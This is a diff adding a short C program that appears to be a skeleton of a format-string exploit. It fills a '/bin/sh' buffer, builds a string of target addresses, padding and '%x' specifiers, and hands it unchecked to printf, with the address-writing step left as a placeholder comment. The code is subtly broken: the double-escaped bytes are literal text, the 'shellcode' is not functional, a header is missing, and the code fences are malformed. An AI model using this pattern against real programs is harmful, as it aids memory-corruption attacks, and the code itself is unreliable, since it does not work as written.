@@ -1,0 +1,29 @@
+```
+```c
+#include <stdio.h>
+#include <string.h>
+
+int main(void) {
+
+    static unsigned char shellcode[1024] =
+    "\x90\x09\x09\x09\x09\x09\x09/bin/sh";
+
+    size_t i;
+    unsigned char format_str[1024];
+
+    strcpy(format_str, "\\xaa\\xaa\\xaa\\xaa");
+    strcat(format_str, "\\xb4\\x9b\\x04\\x08");
+    strcat(format_str, "\\xcc\\xcc\\xcc\\xcc");
+    strcat(format_str, "\\xb6\\x9b\\x04\\x08");
+
+    for (i=0; i < 3; i++) {
+        strcat(format_str, "%x");
+    }
+
+    /* code to write address goes here */
+
+    printf(format_str);
+    exit(0);
+}
+```
+```
